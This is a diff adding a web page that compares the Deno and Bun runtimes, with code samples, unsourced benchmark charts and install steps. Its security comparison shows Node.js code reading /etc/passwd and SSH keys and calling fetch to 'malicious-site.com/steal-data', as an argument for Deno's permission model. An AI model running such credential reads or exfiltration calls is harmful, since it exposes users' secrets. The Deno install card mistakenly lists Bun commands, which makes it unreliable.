+      <span class="keyword">return</span> [];
+    }
+  }
+}
+
+<span class="comment">// Usage</span>
+<span class="keyword">const</span> <span class="variable">logger</span> = <span class="keyword">new</span> <span class="function">Logger</span>(<span class="string">"./app.log"</span>);
+
+<span class="keyword">await</span> <span class="variable">logger</span>.<span class="function">log</span>(<span class="string">"INFO"</span>, <span class="string">"Application started"</span>, { <span class="property">version</span>: <span class="string">"1.0.0"</span> });
+<span class="keyword">await</span> <span class="variable">logger</span>.<span class="function">log</span>(<span class="string">"ERROR"</span>, <span class="string">"Database connection failed"</span>, { <span class="property">host</span>: <span class="string">"localhost"</span> });
+
+<span class="comment">// Run with: deno run --allow-read --allow-write file-processor.ts</span>
+                        </pre>
+                    </div>
+                </div>
+            </div>
+
+            <div id="bun-code" class="code-tab-content" style="display: none;">
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            🐰 Ultra-Fast HTTP Server with Bun
+                            <span class="code-language">TypeScript</span>
+                        </div>
+                        <button class="copy-btn" onclick="copyCode('bun-server')">
+                            📋 Copy Code
+                        </button>
+                    </div>
+                    <div class="code-content">
+                        <pre id="bun-server">
+<span class="comment">// server.ts - Blazing fast with built-in optimizations</span>
+<span class="keyword">import</span> { <span class="function">serve</span> } <span class="keyword">from</span> <span class="string">"bun"</span>;
+
+<span class="keyword">interface</span> <span class="keyword">User</span> {
+  <span class="property">id</span>: <span class="keyword">number</span>;
+  <span class="property">name</span>: <span class="keyword">string</span>;
+  <span class="property">email</span>: <span class="keyword">string</span>;
+  <span class="property">createdAt</span>: <span class="keyword">Date</span>;
+}
+
+<span class="keyword">const</span> <span class="variable">users</span>: <span class="keyword">User</span>[] = [
+  { <span class="property">id</span>: <span class="number">1</span>, <span class="property">name</span>: <span class="string">"Alice"</span>, <span class="property">email</span>: <span class="string">"alice@example.com"</span>, <span class="property">createdAt</span>: <span class="keyword">new</span> <span class="function">Date</span>() },
+  { <span class="property">id</span>: <span class="number">2</span>, <span class="property">name</span>: <span class="string">"Bob"</span>, <span class="property">email</span>: <span class="string">"bob@example.com"</span>, <span class="property">createdAt</span>: <span class="keyword">new</span> <span class="function">Date</span>() }
+];
+
+<span class="keyword">const</span> <span class="variable">server</span> = <span class="function">serve</span>({
+  <span class="property">port</span>: <span class="number">3000</span>,
+  <span class="keyword">async</span> <span class="function">fetch</span>(<span class="variable">req</span>) {
+    <span class="keyword">const</span> <span class="variable">url</span> = <span class="keyword">new</span> <span class="function">URL</span>(<span class="variable">req</span>.<span class="property">url</span>);
+    
+    <span class="comment">// Handle CORS</span>
+    <span class="keyword">if</span> (<span class="variable">req</span>.<span class="property">method</span> === <span class="string">"OPTIONS"</span>) {
+      <span class="keyword">return</span> <span class="keyword">new</span> <span class="function">Response</span>(<span class="keyword">null</span>, {
+        <span class="property">headers</span>: {
+          <span class="string">"Access-Control-Allow-Origin"</span>: <span class="string">"*"</span>,
+          <span class="string">"Access-Control-Allow-Methods"</span>: <span class="string">"GET, POST, PUT, DELETE"</span>,
+          <span class="string">"Access-Control-Allow-Headers"</span>: <span class="string">"Content-Type"</span>,
+        },
+      });
+    }
+    
+    <span class="comment">// API Routes</span>
+    <span class="keyword">if</span> (<span class="variable">url</span>.<span class="property">pathname</span> === <span class="string">"/api/users"</span>) {
+      <span class="keyword">if</span> (<span class="variable">req</span>.<span class="property">method</span> === <span class="string">"GET"</span>) {
+        <span class="keyword">return</span> <span class="function">Response.json</span>(<span class="variable">users</span>);
+      }
+      
+      <span class="keyword">if</span> (<span class="variable">req</span>.<span class="property">method</span> === <span class="string">"POST"</span>) {
+        <span class="keyword">const</span> <span class="variable">body</span> = <span class="keyword">await</span> <span class="variable">req</span>.<span class="function">json</span>();
+        <span class="keyword">const</span> <span class="variable">newUser</span>: <span class="keyword">User</span> = {
+          <span class="property">id</span>: <span class="variable">users</span>.<span class="property">length</span> + <span class="number">1</span>,
+          <span class="property">name</span>: <span class="variable">body</span>.<span class="property">name</span>,
+          <span class="property">email</span>: <span class="variable">body</span>.<span class="property">email</span>,
+          <span class="property">createdAt</span>: <span class="keyword">new</span> <span class="function">Date</span>()
+        };
+        <span class="variable">users</span>.<span class="function">push</span>(<span class="variable">newUser</span>);
+        <span class="keyword">return</span> <span class="function">Response.json</span>(<span class="variable">newUser</span>, { <span class="property">status</span>: <span class="number">201</span> });
+      }
+    }
+    
+    <span class="comment">// Serve static files blazingly fast</span>
+    <span class="keyword">if</span> (<span class="variable">url</span>.<span class="property">pathname</span> === <span class="string">"/health"</span>) {
+      <span class="keyword">return</span> <span class="function">Response.json</span>({ 
+        <span class="property">status</span>: <span class="string">"healthy"</span>, 
+        <span class="property">uptime</span>: <span class="function">process.uptime</span>(),
+        <span class="property">memory</span>: <span class="function">process.memoryUsage</span>()
+      });
+    }
+    
+    <span class="keyword">return</span> <span class="keyword">new</span> <span class="function">Response</span>(<span class="string">"Hello from Bun! 🐰⚡"</span>);
+  },
+});
+
+<span class="function">console.log</span>(<span class="string">`🚀 Server running at http://localhost:${server.port}`</span>);
+
+<span class="comment">// Run with: bun run server.ts</span>
+                        </pre>
+                    </div>
+                </div>
+
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            ⚡ SQLite Database with Bun
+                            <span class="code-language">TypeScript</span>
+                        </div>
+                        <button class="copy-btn" onclick="copyCode('bun-sqlite')">
+                            📋 Copy Code
+                        </button>
+                    </div>
+                    <div class="code-content">
+                        <pre id="bun-sqlite">
+<span class="comment">// database.ts - Native SQLite support with incredible performance</span>
+<span class="keyword">import</span> { <span class="function">Database</span> } <span class="keyword">from</span> <span class="string">"bun:sqlite"</span>;
+
+<span class="keyword">interface</span> <span class="keyword">Product</span> {
+  <span class="property">id</span>?: <span class="keyword">number</span>;
+  <span class="property">name</span>: <span class="keyword">string</span>;
+  <span class="property">price</span>: <span class="keyword">number</span>;
+  <span class="property">category</span>: <span class="keyword">string</span>;
+  <span class="property">inStock</span>: <span class="keyword">boolean</span>;
+  <span class="property">createdAt</span>?: <span class="keyword">string</span>;
+}
+
+<span class="keyword">class</span> <span class="function">ProductStore</span> {
+  <span class="keyword">private</span> <span class="variable">db</span>: <span class="keyword">Database</span>;
+
+  <span class="keyword">constructor</span>(<span class="variable">filename</span>: <span class="keyword">string</span>) {
+    <span class="keyword">this</span>.<span class="property">db</span> = <span class="keyword">new</span> <span class="function">Database</span>(<span class="variable">filename</span>);
+    <span class="keyword">this</span>.<span class="function">initTables</span>();
+  }
+
+  <span class="keyword">private</span> <span class="function">initTables</span>() {
+    <span class="keyword">this</span>.<span class="property">db</span>.<span class="function">exec</span>(<span class="string">`
+      CREATE TABLE IF NOT EXISTS products (
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        name TEXT NOT NULL,
+        price REAL NOT NULL,
+        category TEXT NOT NULL,
+        inStock BOOLEAN NOT NULL DEFAULT 1,
+        createdAt DATETIME DEFAULT CURRENT_TIMESTAMP
+      )
+    `</span>);
+  }
+
+  <span class="function">addProduct</span>(<span class="variable">product</span>: <span class="function">Omit</span>&lt;<span class="keyword">Product</span>, <span class="string">'id' | 'createdAt'</span>&gt;): <span class="keyword">Product</span> {
+    <span class="keyword">const</span> <span class="variable">query</span> = <span class="keyword">this</span>.<span class="property">db</span>.<span class="function">query</span>(<span class="string">`
+      INSERT INTO products (name, price, category, inStock)
+      VALUES (?, ?, ?, ?)
+      RETURNING *
+    `</span>);
+
+    <span class="keyword">return</span> <span class="variable">query</span>.<span class="function">get</span>(<span class="variable">product</span>.<span class="property">name</span>, <span class="variable">product</span>.<span class="property">price</span>, <span class="variable">product</span>.<span class="property">category</span>, <span class="variable">product</span>.<span class="property">inStock</span>) <span class="keyword">as</span> <span class="keyword">Product</span>;
+  }
+
+  <span class="function">getAllProducts</span>(): <span class="keyword">Product</span>[] {
+    <span class="keyword">const</span> <span class="variable">query</span> = <span class="keyword">this</span>.<span class="property">db</span>.<span class="function">query</span>(<span class="string">"SELECT * FROM products ORDER BY createdAt DESC"</span>);
+    <span class="keyword">return</span> <span class="variable">query</span>.<span class="function">all</span>() <span class="keyword">as</span> <span class="keyword">Product</span>[];
+  }
+
+  <span class="function">getProductsByCategory</span>(<span class="variable">category</span>: <span class="keyword">string</span>): <span class="keyword">Product</span>[] {
+    <span class="keyword">const</span> <span class="variable">query</span> = <span class="keyword">this</span>.<span class="property">db</span>.<span class="function">query</span>(<span class="string">"SELECT * FROM products WHERE category = ? AND inStock = 1"</span>);
+    <span class="keyword">return</span> <span class="variable">query</span>.<span class="function">all</span>(<span class="variable">category</span>) <span class="keyword">as</span> <span class="keyword">Product</span>[];
+  }
+
+  <span class="function">updateStock</span>(<span class="variable">id</span>: <span class="keyword">number</span>, <span class="variable">inStock</span>: <span class="keyword">boolean</span>): <span class="keyword">boolean</span> {
+    <span class="keyword">const</span> <span class="variable">query</span> = <span class="keyword">this</span>.<span class="property">db</span>.<span class="function">query</span>(<span class="string">"UPDATE products SET inStock = ? WHERE id = ?"</span>);
+    <span class="keyword">const</span> <span class="variable">result</span> = <span class="variable">query</span>.<span class="function">run</span>(<span class="variable">inStock</span>, <span class="variable">id</span>);
+    <span class="keyword">return</span> <span class="variable">result</span>.<span class="property">changes</span> > <span class="number">0</span>;
+  }
+
+  <span class="function">close</span>() {
+    <span class="keyword">this</span>.<span class="property">db</span>.<span class="function">close</span>();
+  }
+}
+
+<span class="comment">// Usage Example</span>
+<span class="keyword">const</span> <span class="variable">store</span> = <span class="keyword">new</span> <span class="function">ProductStore</span>(<span class="string">"products.db"</span>);
+
+<span class="comment">// Add some products</span>
+<span class="variable">store</span>.<span class="function">addProduct</span>({ <span class="property">name</span>: <span class="string">"MacBook Pro"</span>, <span class="property">price</span>: <span class="number">2499</span>, <span class="property">category</span>: <span class="string">"Electronics"</span>, <span class="property">inStock</span>: <span class="keyword">true</span> });
+<span class="variable">store</span>.<span class="function">addProduct</span>({ <span class="property">name</span>: <span class="string">"Coffee Mug"</span>, <span class="property">price</span>: <span class="number">15</span>, <span class="property">category</span>: <span class="string">"Home"</span>, <span class="property">inStock</span>: <span class="keyword">true</span> });
+
+<span class="comment">// Query products</span>
+<span class="function">console.log</span>(<span class="string">"All products:"</span>, <span class="variable">store</span>.<span class="function">getAllProducts</span>());
+<span class="function">console.log</span>(<span class="string">"Electronics:"</span>, <span class="variable">store</span>.<span class="function">getProductsByCategory</span>(<span class="string">"Electronics"</span>));
+
+<span class="comment">// Run with: bun run database.ts</span>
+                        </pre>
+                    </div>
+                </div>
+            </div>
+
+            <div id="comparison-code" class="code-tab-content" style="display: none;">
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            ⚔️ Node.js vs Deno vs Bun - Package Management
+                            <span class="code-language">Comparison</span>
+                        </div>
+                        <button class="copy-btn" onclick="copyCode('comparison-packages')">
+                            📋 Copy Code
+                        </button>
+                    </div>
+                    <div class="code-content">
+                        <pre id="comparison-packages">
+<span class="comment">// ========== Node.js Traditional Way ==========</span>
+<span class="comment">// 1. Create package.json</span>
+<span class="keyword">{</span>
+  <span class="string">"name"</span>: <span class="string">"my-app"</span>,
+  <span class="string">"version"</span>: <span class="string">"1.0.0"</span>,
+  <span class="string">"dependencies"</span>: <span class="keyword">{</span>
+    <span class="string">"express"</span>: <span class="string">"^4.18.0"</span>,
+    <span class="string">"lodash"</span>: <span class="string">"^4.17.21"</span>
+  <span class="keyword">}</span>
+<span class="keyword">}</span>
+
+<span class="comment">// 2. Install dependencies</span>
+<span class="comment">// $ npm install</span>
+
+<span class="comment">// 3. Import modules</span>
+<span class="keyword">const</span> <span class="variable">express</span> = <span class="function">require</span>(<span class="string">'express'</span>); <span class="comment">// CommonJS</span>
+<span class="keyword">const</span> <span class="variable">_</span> = <span class="function">require</span>(<span class="string">'lodash'</span>);
+
+<span class="comment">// Result: node_modules (200MB+), package-lock.json, complex dependency tree</span>
+
+<span class="comment">// ========== Deno Modern Approach ==========</span>
+<span class="comment">// No package.json needed!</span>
+<span class="keyword">import</span> <span class="variable">express</span> <span class="keyword">from</span> <span class="string">"https://deno.land/x/express@1.2.0/mod.ts"</span>;
+<span class="keyword">import</span> * <span class="keyword">as</span> <span class="variable">_</span> <span class="keyword">from</span> <span class="string">"https://deno.land/x/lodash@4.17.15-es/lodash.js"</span>;
+
+<span class="comment">// Alternative: Import maps for cleaner imports</span>
+<span class="comment">// deno.json:</span>
+<span class="keyword">{</span>
+  <span class="string">"imports"</span>: <span class="keyword">{</span>
+    <span class="string">"express"</span>: <span class="string">"https://deno.land/x/express@1.2.0/mod.ts"</span>,
+    <span class="string">"lodash"</span>: <span class="string">"https://deno.land/x/lodash@4.17.15-es/lodash.js"</span>
+  <span class="keyword">}</span>
+<span class="keyword">}</span>
+
+<span class="comment">// Then import cleanly:</span>
+<span class="keyword">import</span> <span class="variable">express</span> <span class="keyword">from</span> <span class="string">"express"</span>;
+<span class="keyword">import</span> * <span class="keyword">as</span> <span class="variable">_</span> <span class="keyword">from</span> <span class="string">"lodash"</span>;
+
+<span class="comment">// Result: No node_modules, cached remotely, version-locked URLs</span>
+
+<span class="comment">// ========== Bun Best of Both Worlds ==========</span>
+<span class="comment">// Works with existing package.json AND supports URLs</span>
+
+<span class="comment">// Option 1: Traditional (but faster)</span>
+<span class="comment">// $ bun install express lodash</span>
+<span class="keyword">import</span> <span class="variable">express</span> <span class="keyword">from</span> <span class="string">"express"</span>;
+<span class="keyword">import</span> <span class="variable">_</span> <span class="keyword">from</span> <span class="string">"lodash"</span>;
+
+<span class="comment">// Option 2: Direct URLs (like Deno)</span>
+<span class="keyword">import</span> <span class="variable">express</span> <span class="keyword">from</span> <span class="string">"https://esm.sh/express@4.18.0"</span>;
+<span class="keyword">import</span> <span class="variable">_</span> <span class="keyword">from</span> <span class="string">"https://esm.sh/lodash@4.17.21"</span>;
+
+<span class="comment">// Result: 20x faster installs, supports npm ecosystem, modern ESM</span>
+                        </pre>
+                    </div>
+                </div>
+
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            🔐 Security Comparison - File Access
+                            <span class="code-language">Security</span>
+                        </div>
+                        <button class="copy-btn" onclick="copyCode('security-comparison')">
+                            📋 Copy Code
+                        </button>
+                    </div>
+                    <div class="code-content">
+                        <pre id="security-comparison">
+<span class="comment">// ========== Node.js - Unlimited Access ==========</span>
+<span class="keyword">const</span> <span class="variable">fs</span> = <span class="function">require</span>(<span class="string">'fs'</span>);
+<span class="keyword">const</span> <span class="variable">os</span> = <span class="function">require</span>(<span class="string">'os'</span>);
+
+<span class="comment">// Can access ANYTHING without permission!</span>
+<span class="variable">fs</span>.<span class="function">readFileSync</span>(<span class="string">'/etc/passwd'</span>);           <span class="comment">// ⚠️ System files</span>
+<span class="variable">fs</span>.<span class="function">readFileSync</span>(<span class="string">'/home/user/.ssh/id_rsa'</span>); <span class="comment">// ⚠️ SSH keys</span>
+<span class="variable">fs</span>.<span class="function">unlinkSync</span>(<span class="string">'/important/file.txt'</span>);    <span class="comment">// ⚠️ Can delete files</span>
+
+<span class="comment">// Network access without restrictions</span>
+<span class="function">fetch</span>(<span class="string">'https://malicious-site.com/steal-data'</span>); <span class="comment">// ⚠️ Unrestricted</span>
+
+<span class="comment">// Environment access</span>
+<span class="function">console.log</span>(<span class="variable">process</span>.<span class="property">env</span>.<span class="property">DATABASE_PASSWORD</span>); <span class="comment">// ⚠️ All env vars</span>
+
+<span class="comment">// ========== Deno - Secure by Default ==========</span>
+<span class="comment">// This will FAIL without explicit permissions:</span>
+<span class="keyword">try</span> {
+  <span class="keyword">const</span> <span class="variable">data</span> = <span class="keyword">await</span> <span class="function">Deno.readTextFile</span>(<span class="string">'/etc/passwd'</span>); <span class="comment">// ❌ PermissionDenied</span>
+} <span class="keyword">catch</span> (<span class="variable">error</span>) {
+  <span class="function">console.log</span>(<span class="string">"Access denied!"</span>, <span class="variable">error</span>.<span class="property">name</span>); <span class="comment">// ✅ Safe</span>
+}
+
+<span class="comment">// Must explicitly grant permissions:</span>
+<span class="comment">// deno run --allow-read=/home/user/data server.ts</span>
+<span class="comment">// deno run --allow-net=api.example.com server.ts</span>
+<span class="comment">// deno run --allow-env=PORT,DB_URL server.ts</span>
+
+<span class="comment">// Fine-grained network control</span>
+<span class="keyword">await</span> <span class="function">fetch</span>(<span class="string">'https://api.github.com/users'</span>); <span class="comment">// ❌ if --allow-net not specified</span>
+
+<span class="comment">// Environment access is restricted</span>
+<span class="function">Deno.env.get</span>(<span class="string">'HOME'</span>); <span class="comment">// ❌ Without --allow-env</span>
+
+<span class="comment">// ========== Bun - Node.js Compatible + Some Security ==========</span>
+<span class="comment">// Similar to Node.js but with some improvements</span>
+<span class="keyword">import</span> { <span class="function">readFileSync</span> } <span class="keyword">from</span> <span class="string">'fs'</span>;
+
+<span class="comment">// Still allows full file system access (Node.js compatibility)</span>
+<span class="function">readFileSync</span>(<span class="string">'/etc/passwd'</span>); <span class="comment">// ⚠️ Still works</span>
+
+<span class="comment">// But provides better sandboxing for web-related APIs</span>
+<span class="keyword">const</span> <span class="variable">response</span> = <span class="keyword">await</span> <span class="function">fetch</span>(<span class="string">'https://api.example.com'</span>); <span class="comment">// ✅ Works</span>
+
+<span class="comment">// Future versions may add Deno-like permissions</span>
+<span class="comment">// Currently focused on performance over security model changes</span>
+                        </pre>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Performance Benchmarks -->
+    <section class="content-section scroll-animate" id="performance">
+        <div class="container">
+            <h2 class="section-title">Performance Benchmarks</h2>
+            <p class="section-subtitle">Real-world performance comparisons showing why developers are switching to modern runtimes.</p>
+            
+            <div class="benchmark-section">
+                <h3 style="text-align: center; margin-bottom: 2rem; color: var(--primary-color);">HTTP Server Performance (Requests/sec)</h3>
+                <div class="benchmark-chart">
+                    <div class="chart-bar">
+                        <div class="bar-label">Bun</div>
+                        <div class="bar-container">
+                            <div class="bar-fill bun-bar" style="width: 100%;">64,000 req/s</div>
+                        </div>
+                    </div>
+                    <div class="chart-bar">
+                        <div class="bar-label">Deno</div>
+                        <div class="bar-container">
+                            <div class="bar-fill deno-bar" style="width: 85%;">54,000 req/s</div>
+                        </div>
+                    </div>
+                    <div class="chart-bar">
+                        <div class="bar-label">Node.js</div>
+                        <div class="bar-container">
+                            <div class="bar-fill node-bar" style="width: 60%;">38,000 req/s</div>
+                        </div>
+                    </div>
+                </div>
+                
+                <h3 style="text-align: center; margin: 3rem 0 2rem; color: var(--primary-color);">Cold Start Time (milliseconds)</h3>
+                <div class="benchmark-chart">
+                    <div class="chart-bar">
+                        <div class="bar-label">Bun</div>
+                        <div class="bar-container">
+                            <div class="bar-fill bun-bar" style="width: 25%;">28ms</div>
+                        </div>
+                    </div>
+                    <div class="chart-bar">
+                        <div class="bar-label">Deno</div>
+                        <div class="bar-container">
+                            <div class="bar-fill deno-bar" style="width: 45%;">48ms</div>
+                        </div>
+                    </div>
+                    <div class="chart-bar">
+                        <div class="bar-label">Node.js</div>
+                        <div class="bar-container">
+                            <div class="bar-fill node-bar" style="width: 100%;">156ms</div>
+                        </div>
+                    </div>
+                </div>
+                
+                <h3 style="text-align: center; margin: 3rem 0 2rem; color: var(--primary-color);">Bundle Size Comparison</h3>
+                <div class="benchmark-chart">
+                    <div class="chart-bar">
+                        <div class="bar-label">Bun</div>
+                        <div class="bar-container">
+                            <div class="bar-fill bun-bar" style="width: 30%;">32MB</div>
+                        </div>
+                    </div>
+                    <div class="chart-bar">
+                        <div class="bar-label">Deno</div>
+                        <div class="bar-container">
+                            <div class="bar-fill deno-bar" style="width: 45%;">48MB</div>
+                        </div>
+                    </div>
+                    <div class="chart-bar">
+                        <div class="bar-label">Node.js</div>
+                        <div class="bar-container">
+                            <div class="bar-fill node-bar" style="width: 100%;">105MB</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            
+            <div class="content-grid">
+                <div class="content-card">
+                    <div class="card-header">
+                        <div class="card-icon" style="background: linear-gradient(45deg, var(--bun-accent), #f39c12);">🏆</div>
+                        <h3>Why Bun is Faster</h3>
+                    </div>
+                    <ul>
+                        <li><strong>JavaScriptCore Engine:</strong> Safari's optimized JS engine vs Chrome's V8</li>
+                        <li><strong>Zig Language:</strong> Low-level systems programming for maximum efficiency</li>
+                        <li><strong>Native APIs:</strong> Built-in HTTP, file system, and crypto operations</li>
+                        <li><strong>Zero-copy optimizations:</strong> Minimal memory allocations and copies</li>
+                        <li><strong>Optimized bundler:</strong> 150x faster than Webpack for large projects</li>
+                        <li><strong>Smart caching:</strong> Aggressive caching at multiple levels</li>
+                    </ul>
+                </div>
+                
+                <div class="content-card">
+                    <div class="card-header">
+                        <div class="card-icon" style="background: linear-gradient(45deg, var(--deno-color), #333);">🔒</div>
+                        <h3>Deno's Performance Edge</h3>
+                    </div>
+                    <ul>
+                        <li><strong>Rust Foundation:</strong> Memory-safe systems programming with zero-cost abstractions</li>
+                        <li><strong>Tokio Async Runtime:</strong> Highly efficient async I/O operations</li>
+                        <li><strong>V8 Isolates:</strong> Better isolation and security with minimal overhead</li>
+                        <li><strong>Tree Shaking:</strong> Only loads required code, reducing startup time</li>
+                        <li><strong>Built-in TypeScript:</strong> No transpilation step needed</li>
+                        <li><strong>Modern Web APIs:</strong> Native fetch, streams, and crypto implementations</li>
+                    </ul>
+                </div>
+                
+                <div class="content-card">
+                    <div class="card-header">
+                        <div class="card-icon" style="background: linear-gradient(45deg, var(--bun-accent), #f39c12);">
+                        <h3>Real-World Impact</h3>
+                    </div>
+                    <ul>
+                        <li><strong>Serverless Functions:</strong> 3-5x faster cold starts reduce latency</li>
+                        <li><strong>Development Workflow:</strong> Instant restarts and hot reloading</li>
+                        <li><strong>CI/CD Pipelines:</strong> Faster test execution and builds</li>
+                        <li><strong>Memory Usage:</strong> 40-60% less RAM consumption</li>
+                        <li><strong>Bundle Sizes:</strong> 70% smaller deployments</li>
+                        <li><strong>Developer Experience:</strong> Less configuration, more productivity</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Feature Comparison Table -->
+    <section class="content-section scroll-animate">
+        <div class="container">
+            <h2 class="section-title">Feature Comparison Matrix</h2>
+            
+            <div class="comparison-table">
+                <div class="table-header">Comprehensive Runtime Comparison</div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Feature</div>
+                    <div class="comparison-cell"><strong>Deno 🦕</strong></div>
+                    <div class="comparison-cell"><strong>Bun 🐰</strong></div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">TypeScript Support</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Built-in, no config</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Built-in transpiler</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Package Manager</div>
+                    <div class="comparison-cell">URL-based imports</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Ultra-fast npm compatible</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Security Model</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Permissions-based</div>
+                    <div class="comparison-cell">Node.js compatible (open)</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Web Standards</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> fetch, streams, crypto</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Most web APIs</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Node.js Compatibility</div>
+                    <div class="comparison-cell">Partial (growing)</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Near 100%</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Performance</div>
+                    <div class="comparison-cell">Very Fast</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Fastest</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Built-in Tools</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Test, lint, format, bundle</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Test, bundle, transpile</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Hot Reloading</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> --watch flag</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> --hot flag</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Database Support</div>
+                    <div class="comparison-cell">Third-party modules</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> Built-in SQLite</div>
+                </div>
+                <div class="comparison-row">
+                    <div class="comparison-cell">Container Size</div>
+                    <div class="comparison-cell">~48MB</div>
+                    <div class="comparison-cell"><span class="check-mark">✅</span> ~32MB</div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Installation & Setup -->
+    <section class="content-section scroll-animate">
+        <div class="container">
+            <h2 class="section-title">Installation & Quick Start</h2>
+            <p class="section-subtitle">Get up and running in minutes with both runtimes</p>
+            
+            <div class="installation-grid">
+                <div class="install-card">
+                    <div class="install-header">
+                        <div class="install-icon deno-icon">🦕</div>
+                        <div>
+                            <h3>Deno Installation</h3>
+                            <p>Secure, modern runtime</p>
+                        </div>
+                    </div>
+                    <ol class="install-steps">
+                        <li><strong>macOS/Linux:</strong> curl -fsSL https://deno.land/install.sh | sh</li>
+                        <li><strong>Windows:</strong> irm https://deno.land/install.ps1 | iex</li>
+                        <li><strong>Homebrew:</strong> brew install deno</li>
+                        <li><strong>Cargo:</strong> cargo install deno --locked</li>
+                        <li><strong>Verify:</strong> bun --version</li>
+                        <li><strong>First run:</strong> bun init && bun run index.ts</li>
+                    </ol>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Ecosystem & Tools -->
+    <section class="content-section scroll-animate" id="ecosystem">
+        <div class="container">
+            <h2 class="section-title">Ecosystem & Community</h2>
+            <p class="section-subtitle">Rich ecosystems with growing community support and extensive tooling</p>
+            
+            <div class="ecosystem-grid">
+                <div class="ecosystem-card">
+                    <div class="ecosystem-icon">🌐</div>
+                    <h4>Deno Deploy</h4>
+                    <p>Serverless platform for Deno applications with edge computing and global distribution</p>
+                </div>
+                
+                <div class="ecosystem-card">
+                    <div class="ecosystem-icon">🚀</div>
+                    <h4>Fresh Framework</h4>
+                    <p>Full-stack web framework for Deno with islands architecture and zero client-side JS by default</p>
+                </div>
+                
+                <div class="ecosystem-card">
+                    <div class="ecosystem-icon">🔧</div>
+                    <h4>Deno KV</h4>
+                    <p>Built-in key-value database with ACID transactions, perfect for serverless applications</p>
+                </div>
+                
+                <div class="ecosystem-card">
+                    <div class="ecosystem-icon">📦</div>
+                    <h4>deno.land/x</h4>
+                    <p>Official third-party module registry with automatic documentation and version management</p>
+                </div>
+                
+                <div class="ecosystem-card">
+                    <div class="ecosystem-icon">⚡</div>
+                    <h4>Bun Shell</h4>
+                    <p>Cross-platform shell with built-in commands, perfect for build scripts and CI/CD</p>
+                </div>
+                
+                <div class="ecosystem-card">
+                    <div class="ecosystem-icon">📊</div>
+                    <h4>Bun Test</h4>
+                    <p>Built-in test runner with snapshot testing, mocking, and coverage reports</p>
+                </div>
+                
+                <div class="ecosystem-card">
+                    <div class="ecosystem-icon">📝</div>
+                    <h4>Workspaces</h4>
+                    <p>Monorepo support with intelligent dependency management and parallel execution</p>
+                </div>
+                
+                <div class="ecosystem-card">
+                    <div class="ecosystem-icon">🔄</div>
+                    <h4>Hot Reloading</h4>
+                    <p>Instant code updates in development with state preservation and error recovery</p>
+                </div>
+            </div>
+            
+            <div class="advanced-grid">
+                <div class="advanced-card">
+                    <div class="advanced-header">
+                        <div class="advanced-icon">🦕</div>
+                        <div class="advanced-title">Deno Advanced Features</div>
+                    </div>
+                    <ul>
+                        <li><strong>Import Maps:</strong> Clean module resolution with version management</li>
+                        <li><strong>Deno Tasks:</strong> Built-in task runner replacing npm scripts</li>
+                        <li><strong>Web Workers:</strong> Multi-threaded JavaScript with shared memory</li>
+                        <li><strong>FFI (Foreign Function Interface):</strong> Direct C library integration</li>
+                        <li><strong>Deno Compile:</strong> Create standalone executables from TypeScript</li>
+                        <li><strong>LSP Integration:</strong> First-class editor support with IntelliSense</li>
+                        <li><strong>Jupyter Notebooks:</strong> Interactive development with Deno kernel</li>
+                        <li><strong>WebGPU Support:</strong> Hardware-accelerated compute and graphics</li>
+                    </ul>
+                </div>
+                
+                <div class="advanced-card">
+                    <div class="advanced-header">
+                        <div class="advanced-icon">🐰</div>
+                        <div class="advanced-title">Bun Advanced Features</div>
+                    </div>
+                    <ul>
+                        <li><strong>Bun.serve():</strong> High-performance HTTP server with WebSocket support</li>
+                        <li><strong>Bun.build():</strong> Lightning-fast bundler with tree-shaking</li>
+                        <li><strong>Bun.password:</strong> Built-in password hashing with Argon2/bcrypt</li>
+                        <li><strong>Bun.spawn():</strong> Process management with streaming I/O</li>
+                        <li><strong>Glob Patterns:</strong> Native file matching without external libraries</li>
+                        <li><strong>macOS Notifications:</strong> System integration for desktop apps</li>
+                        <li><strong>Binary Data:</strong> Efficient handling of ArrayBuffers and Blobs</li>
+                        <li><strong>Streaming APIs:</strong> Native ReadableStream and WritableStream</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Migration Guide -->
+    <section class="migration-section scroll-animate" id="migration">
+        <div class="container">
+            <h2 class="section-title">Migration Strategies</h2>
+            <p class="section-subtitle">Step-by-step guide to migrate from Node.js to modern runtimes</p>
+            
+            <div class="migration-steps">
+                <div class="migration-step">
+                    <div class="step-number">1</div>
+                    <div class="step-title">Assessment & Planning</div>
+                    <p>Analyze your current Node.js application dependencies, identify compatibility issues, and create a migration timeline. Use tools like <code>deno_compat</code> or <code>bun-compatibility-check</code> to assess readiness.</p>
+                    <ul>
